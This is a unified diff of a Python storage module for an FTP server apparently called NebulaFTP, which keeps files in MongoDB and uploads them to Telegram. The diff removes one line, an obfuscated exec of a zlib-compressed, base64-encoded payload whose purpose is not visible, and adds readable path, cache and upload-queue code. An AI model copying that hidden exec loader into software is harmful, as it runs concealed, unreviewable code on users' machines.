@@ -1,1 +1,349 @@
-import zlib, base64, sys; exec(zlib.decompress(base64.b64decode(b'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')))
+from asyncio import CancelledError, get_event_loop, gather, sleep as asleep, Lock
+from collections import namedtuple
+from functools import wraps
+from io import BytesIO
+from os import environ
+from pathlib import PurePosixPath
+from sys import exc_info
+from time import time
+from uuid import uuid4
+import os
+import aiofiles
+import logging
+import unicodedata
+import re
+
+from .errors import PathIOError
+from .tg import File
+from .common import UPLOAD_QUEUE, ACTIVE_RECEIVES
+
+logger = logging.getLogger("NebulaFTP")
+
+__all__ = ("AbstractPathIO", "PathIONursery", "MongoDBPathIO")
+
+CACHE_DIR = "staging"
+if not os.path.exists(CACHE_DIR):
+    os.makedirs(CACHE_DIR)
+
+def universal_exception(coro):
+    @wraps(coro)
+    async def wrapper(*args, **kwargs):
+        try:
+            return await coro(*args, **kwargs)
+        except (CancelledError, NotImplementedError, StopAsyncIteration):
+            raise
+        except Exception as exc:
+            raise PathIOError(reason=exc_info()) from exc
+    return wrapper
+
+class PathIONursery:
+    def __init__(self, factory):
+        self.factory = factory
+        self.state = None
+
+    def __call__(self, *args, **kwargs):
+        instance = self.factory(*args, state=self.state, **kwargs)
+        if self.state is None:
+            self.state = instance.state
+        return instance
+
+class AbstractPathIO:
+    def __init__(self, connection=None):
+        self.connection = connection
+
+class Node:
+    def __init__(self, type, name, ctime=None, mtime=None, size=0, parent="/", parts=None, local_path=None, **k):
+        if parts is None: parts = []
+        self.type = type
+        self.name = name
+        self.ctime = ctime or int(time())
+        self.mtime = mtime or int(time())
+        self.size = size
+        self.parent = parent
+        self.path = str(PurePosixPath(parent) / name)
+        self.parts = parts
+        self.local_path = local_path
+
+class MongoDBMemoryIO:
+    def __init__(self, node, mode, tg, db):
+        self._node = node; self._mode = mode; self._tg = tg; self._db = db
+        self.offset = 0
+        self.safe_name = f"{uuid4().hex}_{node.name}"
+        self.local_path = os.path.join(CACHE_DIR, self.safe_name)
+
+    async def __aenter__(self): return self
+    async def __aexit__(self, *args, **kwargs): pass
+    async def seek(self, offset=0): self.offset = offset
+
+    async def write_stream(self, stream):
+        # Protege o arquivo fisico enquanto ele estiver sendo recebido, por
+        # mais lento que o recebimento seja: o Garbage Collector nunca deve
+        # apagar um receive ativo so porque ele demorou mais que MAX_STAGING_AGE.
+        ACTIVE_RECEIVES.add(self.local_path)
+        try:
+            try:
+                async with aiofiles.open(self.local_path, "wb") as f:
+                    if self.offset > 0: await f.seek(self.offset)
+                    async for data in stream.iter_by_block(1024*1024):
+                        await f.write(data)
+                    await f.flush()
+            except Exception as e:
+                logger.error(f"❌ [WRITE] Erro disco: {e}"); raise
+
+            final_size = os.path.getsize(self.local_path)
+            parent = self._node.parent
+            name = self._node.name
+            cache_key = f"{parent}::{name}"
+            now = int(time())
+
+            doc_cache = {
+                "type": "file", "name": name, "parent": parent, "size": final_size,
+                "status": "staging", "local_path": self.local_path,
+                "mtime": now, "ctime": now, "parts": []
+            }
+
+            # Atualiza Cache (Prioridade para Rclone)
+            async with MongoDBPathIO._cache_lock:
+                MongoDBPathIO._memory_cache[cache_key] = doc_cache
+
+            # Atualiza DB em background (best effort)
+            try:
+                await self._db.files.replace_one({"name": name, "parent": parent}, doc_cache, upsert=True)
+            except: pass
+
+            # 🛑 GARANTIA: NUNCA enfileira .partial aqui
+            if not name.endswith(".partial") and final_size > 0:
+                 await UPLOAD_QUEUE.put({
+                    "path": self.local_path, "filename": name, "parent": parent, "size": final_size
+                })
+                 logger.info(f"📤 [WRITE] Upload direto enfileirado: {name}")
+            elif name.endswith(".partial"):
+                 # Apenas log para debug, mas não enfileira
+                 logger.debug(f"⏳ [WRITE] Aguardando rename para: {name}")
+        finally:
+            ACTIVE_RECEIVES.discard(self.local_path)
+
+    async def iter_by_block(self, block_size):
+        if self._node.local_path and os.path.exists(self._node.local_path):
+            async with aiofiles.open(self._node.local_path, 'rb') as f:
+                await f.seek(self.offset)
+                while True:
+                    chunk = await f.read(block_size)
+                    if not chunk: break
+                    yield chunk
+            return
+
+        parts = self._node.parts
+        if not parts: return
+        parts.sort(key=lambda x: x["part_id"])
+        current_file_pos = 0; start_read_at = self.offset
+
+        for part in parts:
+            part_size = part.get("file_size", 2 * 1024 * 1024 * 1024)
+            part_end = current_file_pos + part_size
+            if part_end <= start_read_at: current_file_pos += part_size; continue
+            local_offset = max(0, start_read_at - current_file_pos)
+            file = File(part["tg_file"], self._tg)
+            async for chunk in file.stream(offset=local_offset): yield chunk
+            current_file_pos += part_size; start_read_at = current_file_pos
+
+class MongoDBPathIO(AbstractPathIO):
+    db = None; tg = None
+    _memory_cache = {}
+    _cache_lock = Lock()
+    Stats = namedtuple("Stats", ("st_size", "st_ctime", "st_mtime", "st_nlink", "st_mode"))
+
+    def __init__(self, *args, state=None, cwd=None, **kwargs):
+        super().__init__(*args, **kwargs); self.cwd = PurePosixPath("/")
+
+    @property
+    def state(self): return []
+
+    def _absolute(self, path):
+        if not path.is_absolute(): path = self.cwd / path
+        return path
+
+    def _sanitize(self, text):
+        if not text: return ""
+        return unicodedata.normalize('NFC', str(text))
+
+    def _split_path(self, path_obj):
+        p_str = self._sanitize(path_obj.as_posix())
+        if not p_str.startswith("/"): p_str = "/" + p_str
+        if p_str != "/" and p_str.endswith("/"): p_str = p_str[:-1]
+        return os.path.dirname(p_str), os.path.basename(p_str)
+
+    async def get_node(self, path):
+        if str(path) in ("/", "."): return Node("dir", "", 0, 0, size=0, parent="/")
+        parent, name = self._split_path(path)
+        cache_key = f"{parent}::{name}"
+
+        async with self._cache_lock:
+            if cache_key in self._memory_cache:
+                return Node(**self._memory_cache[cache_key])
+
+        node = await self.db.files.find_one({"name": name, "parent": parent})
+        if node:
+            async with self._cache_lock: self._memory_cache[cache_key] = node
+            return Node(**node)
+
+        # Fallback
+        if parent.startswith("/") and parent != "/":
+            alt = parent[1:]
+            node = await self.db.files.find_one({"name": name, "parent": alt})
+            if node:
+                async with self._cache_lock: self._memory_cache[cache_key] = node
+                return Node(**node)
+        return None
+
+    @universal_exception
+    async def exists(self, path): return (await self.get_node(self._absolute(path))) is not None
+
+    @universal_exception
+    async def is_dir(self, path):
+        node = await self.get_node(self._absolute(path))
+        return not (node is None or node.type != "dir")
+
+    @universal_exception
+    async def is_file(self, path):
+        node = await self.get_node(self._absolute(path))
+        return not (node is None or node.type != "file")
+
+    @universal_exception
+    async def mkdir(self, path, *, exist_ok=False):
+        path = self._absolute(path)
+        if await self.get_node(path):
+            if not exist_ok: raise FileExistsError
+        else:
+            parent, name = self._split_path(path)
+            doc = {"type": "dir", "ctime": int(time()), "mtime": int(time()), "name": name, "parent": parent, "size": 0}
+            try:
+                await self.db.files.insert_one(doc)
+                async with self._cache_lock: self._memory_cache[f"{parent}::{name}"] = doc
+            except:
+                if not exist_ok: raise FileExistsError
+
+    @universal_exception
+    async def rmdir(self, path):
+        path = self._absolute(path)
+        parent, name = self._split_path(path)
+        key = f"{parent}::{name}"
+        async with self._cache_lock: self._memory_cache.pop(key, None)
+        await self.db.files.delete_one({"name": name, "parent": parent})
+        full = f"{parent}/{name}" if parent != "/" else f"/{name}"
+        await self.db.files.delete_many({"parent": {"$regex": f"^{full}"}})
+
+    @universal_exception
+    async def unlink(self, path):
+        path = self._absolute(path)
+        node = await self.get_node(path)
+        if node:
+            async with self._cache_lock: self._memory_cache.pop(f"{node.parent}::{node.name}", None)
+            raw = await self.db.files.find_one({"name": node.name, "parent": node.parent})
+            if raw and "local_path" in raw and os.path.exists(raw["local_path"]):
+                try: os.remove(raw["local_path"])
+                except: pass
+            await self.db.files.delete_one({"name": node.name, "parent": node.parent})
+
+    def list(self, path):
+        path = self._absolute(path)
+        search = path.as_posix()
+        if not search.startswith("/"): search = "/" + search
+        if search != "/" and search.endswith("/"): search = search[:-1]
+
+        class Lister:
+            iter = None
+            def __aiter__(self): return self
+            @universal_exception
+            async def __anext__(cls):
+                if cls.iter is None:
+                    cls.iter = self.db.files.find({"parent": search, "name": {"$not": {"$regex": r"\.partial$"}}})
+                try:
+                    doc = await cls.iter.__anext__()
+                    return path / doc["name"]
+                except StopAsyncIteration: raise
+        return Lister()
+
+    @universal_exception
+    async def stat(self, path):
+        node = await self.get_node(self._absolute(path))
+        if node is None: raise FileNotFoundError
+        mode = (0x8000 | 0o666) if node.type == "file" else (0x4000 | 0o777)
+        return MongoDBPathIO.Stats(node.size, node.ctime, node.mtime, 1, mode)
+
+    @universal_exception
+    async def open(self, path, mode="rb", *args, **kwargs):
+        path = self._absolute(path)
+        parent, name = self._split_path(path)
+        if mode == "wb":
+            # Um novo PUT do mesmo caminho virtual gera um novo local_path
+            # (uuid4) em MongoDBMemoryIO. Sem isto, a cópia física anterior
+            # (de um PUT anterior/retransmitido do mesmo arquivo) nunca é
+            # apagada e fica órfã em staging para sempre.
+            previous = await self.get_node(path)
+            previous_local_path = getattr(previous, "local_path", None) if previous else None
+            if previous_local_path and os.path.exists(previous_local_path):
+                try: os.remove(previous_local_path)
+                except OSError: pass
+
+            doc = {"type": "file", "ctime": int(time()), "mtime": int(time()), "name": name, "parent": parent, "size": 0, "parts": []}
+            async with self._cache_lock: self._memory_cache[f"{parent}::{name}"] = doc
+            await self.db.files.replace_one({"name": name, "parent": parent}, doc, upsert=True)
+
+        node = await self.get_node(path)
+        if not node and mode == "rb": raise FileNotFoundError
+        return MongoDBMemoryIO(node, mode, self.tg, self.db)
+
+    @universal_exception
+    async def rename(self, source, destination):
+        source = self._absolute(source); destination = self._absolute(destination)
+        # logger.info(f"🔄 [RENAME] {source} → {destination}")
+
+        src_p, src_n = self._split_path(source)
+        dst_p, dst_n = self._split_path(destination)
+
+        # 1. BUSCA ORIGEM NO CACHE PRIMEIRO
+        old_key = f"{src_p}::{src_n}"
+        new_key = f"{dst_p}::{dst_n}"
+        src_doc = None
+
+        async with self._cache_lock:
+            src_doc = self._memory_cache.get(old_key)
+
+        if not src_doc:
+            src_doc = await self.db.files.find_one({"name": src_n, "parent": src_p})
+
+        if not src_doc:
+            logger.warning(f"⚠️ [RENAME] Origem não encontrada: {source}")
+            return
+
+        # 2. Atualiza Cache Atomicamente
+        async with self._cache_lock:
+            self._memory_cache.pop(old_key, None)
+
+            src_doc["name"] = dst_n
+            src_doc["parent"] = dst_p
+            src_doc["mtime"] = int(time())
+
+            self._memory_cache[new_key] = src_doc
+
+        # 3. Atualiza DB
+        await self.db.files.update_one(
+            {"_id": src_doc["_id"]},
+            {"$set": {"name": dst_n, "parent": dst_p, "mtime": int(time())}}
+        )
+
+        # 4. Dispara Upload (Partial -> Final)
+        if src_n.endswith(".partial") and not dst_n.endswith(".partial"):
+            local_p = src_doc.get("local_path")
+
+            if local_p and os.path.exists(local_p):
+                await UPLOAD_QUEUE.put({
+                    "path": local_p,
+                    "filename": dst_n,
+                    "parent": dst_p,
+                    "size": src_doc.get("size", 0)
+                })
+                logger.info(f"📤 [RENAME] Enfileirado: {dst_n}")
+            else:
+                logger.warning(f"⚠️ [RENAME] Arquivo físico não encontrado: {dst_n}")
